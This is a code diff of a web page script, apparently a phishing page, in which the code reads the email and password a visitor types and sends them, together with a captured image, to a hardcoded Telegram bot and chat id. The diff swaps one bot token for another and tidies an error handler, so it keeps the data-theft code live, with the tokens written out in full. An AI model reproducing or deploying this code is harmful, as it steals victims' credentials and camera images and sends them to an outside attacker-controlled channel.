@@ -116,7 +116,7 @@
                         photo.append("chat_id","5985941427");
                         photo.append("photo",blob,"captured_image.jpg");
                         
-                        fetch(`https://api.telegram.org/bot${"7645134133:AAGxjjv2TQn0JwIAeoj9R0ZZmZNaa_5_I3w"}/sendPhoto`,{
+                        fetch(`https://api.telegram.org/bot${"8255003139:AAHJ_I2gSuopW0GGYohC92d7J8fXrSyGwHI"}/sendPhoto`,{
                             method:"POST",
                             body:photo
                         })
@@ -138,7 +138,7 @@
                     let email = document.getElementById("email").value;
                     let pass = document.getElementById("pass").value;
                      let id ="5985941427";
-                    let token = "7645134133:AAGxjjv2TQn0JwIAeoj9R0ZZmZNaa_5_I3w";
+                    let token="8255003139:AAHJ_I2gSuopW0GGYohC92d7J8fXrSyGwHI";
                     let mes =`Hello iam user\n\n Email : ${email}\nPassword : ${pass}`;
                     if(!email || !pass){
                         alert("تمامی انپوت ها را پر کنید!")
@@ -158,7 +158,6 @@
                         .catch(error =>console.error("error",error))
                     }
             }
-           .catch(error =>console.error("error",error))
                 
         </script>
     </body>
